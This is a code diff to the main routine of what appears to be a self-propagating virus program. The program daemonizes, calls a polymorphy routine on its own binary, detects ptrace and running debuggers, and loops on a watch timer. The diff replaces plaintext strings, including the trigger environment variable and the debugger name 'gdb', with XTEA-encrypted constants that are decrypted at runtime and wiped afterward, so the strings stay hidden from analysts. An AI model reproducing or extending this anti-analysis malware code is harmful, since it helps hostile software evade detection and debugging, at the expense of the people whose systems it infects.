@@ -12,11 +12,17 @@ int main(int argc, char **argv)
 
     daemonize();
     
-    if(getenv("INIT_PEST"))
+    uint32_t c_env[4] = {0x1e41a5fa, 0x79a472cc, 0x8b3bd8d6, 0x85efd614};
+    char *p_env = decrypt_xtea(sizeof(c_env) / sizeof(uint32_t), c_env);
+    if (!p_env)
+        return 1;
+    if(getenv(p_env))
     {
         polymorphy(argv[0]);
         return 0;
     }
+    memset(p_env, 0, strlen(p_env));
+    free(p_env);
 
 
     if(check_ptrace())
@@ -26,9 +32,13 @@ int main(int argc, char **argv)
         is_rec = true;
     if(argc > 1 && !ft_strcmp(argv[1], "-w"))
         watch = true;
+    uint32_t c_proc[2] = {0x78e118ea, 0x66224eac};
+    char *p_proc = decrypt_xtea(sizeof(c_proc) / sizeof(uint32_t), c_proc);
+    if (!p_proc)
+        return 1;
     do
     {
-        if(!check_process_by_name("gdb"))
+        if(!check_process_by_name(p_proc))
         {
             char *str_path = decrypt_xtea(sizeof(path_test) / sizeof(uint32_t), path_test);
             if(str_path && stat(str_path, &stats) == 0 && S_ISDIR(stats.st_mode))
@@ -49,5 +59,7 @@ int main(int argc, char **argv)
         }
         sleep(5);
     } while(watch);
+    memset(p_proc, 0, strlen(p_proc));
+    free(p_proc);
     return ret;
 }
